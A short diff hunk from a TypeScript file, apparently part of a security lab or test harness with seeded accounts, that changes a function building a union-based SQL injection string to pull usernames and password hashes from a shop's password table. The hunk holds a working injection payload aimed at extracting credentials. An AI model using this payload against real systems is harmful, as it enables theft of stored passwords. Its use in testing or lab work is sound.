@@ -554,7 +554,7 @@ const decodeEntities = (s: string): string => s.replace(/&#39;/g, "'").replace(/
  * shop's results table: name cell, description cell), every page, one line per seeded account.
  */
 export async function shopDump(id: string, mode: string): Promise<string> {
-  const q = `x' UNION SELECT username, 0, password_hash FROM password_store WHERE scope = '${id}/${mode}' -- -`;
+  const q = `x' UNION SELECT username, 0, password_hash FROM nordvik_a02.password_store WHERE scope = '${id}/${mode}' -- -`;
   const names = new Set(SEED_PASSWORDS.map((s) => s.username));
   const found = new Map<string, string>();
   for (let page = 1; page <= 20; page++) {
